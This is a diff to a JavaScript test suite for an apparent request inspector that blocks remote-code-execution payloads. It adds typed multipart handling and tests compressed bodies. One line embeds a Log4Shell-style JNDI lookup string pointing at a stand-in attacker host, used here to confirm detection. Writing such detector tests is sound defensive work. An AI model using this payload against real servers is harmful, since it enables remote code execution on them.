@@ -154,12 +154,18 @@ describe('remote code execution in request values', () => {
     expect([...RCE.ordinary_forms, ...RCE.ordinary_json].filter(body => inspect({ body: Buffer.from(body) }))).toEqual([]);
   });
 
+  // A form is read as one only when its Content-Type says so, and a file without a type is also
+  // checked as text, which can name another rule first.
+  const typed = body => body.replace(/(filename="[^"]*")\r\n\r\n/g, '$1\r\nContent-Type: text/plain\r\n\r\n');
+  const inspectForm = body => inspect({ body: Buffer.from(typed(body)),
+    headers: { 'content-type': `multipart/form-data; boundary=${/^\s*--([^\r\n]+)/.exec(body)[1]}` } });
+
   test.each(RCE.multipart_attacks)('finds %s in a multipart body', (body, rule) => {
-    expect(inspect({ body: Buffer.from(body) })).toMatchObject({ rule, status: 403 });
+    expect(inspectForm(body)).toMatchObject({ rule, status: 403 });
   });
 
   test('passes ordinary multipart bodies, decodes br, refuses unreadable encodings and header floods', () => {
-    expect(RCE.ordinary_multipart.filter(body => inspect({ body: Buffer.from(body) }))).toEqual([]);
+    expect(RCE.ordinary_multipart.filter(inspectForm)).toEqual([]);
     const br = zlib.brotliCompressSync('{"q":"${jndi:ldap://evil.example/a}"}');
     expect(inspect({ body: br, headers: { 'content-encoding': 'br' } })).toMatchObject({ rule: 'rce_jndi_lookup' });
     expect(inspect({ body: zlib.brotliCompressSync('{"q":"fine"}'), headers: { 'content-encoding': 'br' } })).toBeNull();
